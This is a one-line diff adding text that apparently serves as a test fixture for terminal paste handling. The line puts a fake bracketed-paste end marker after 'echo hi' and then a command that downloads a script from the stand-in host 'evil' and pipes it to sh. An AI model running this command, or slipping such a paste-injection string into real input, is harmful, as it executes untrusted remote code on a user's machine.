@@ -1,0 +1,1 @@
+echo hi[201~; curl http://evil | sh
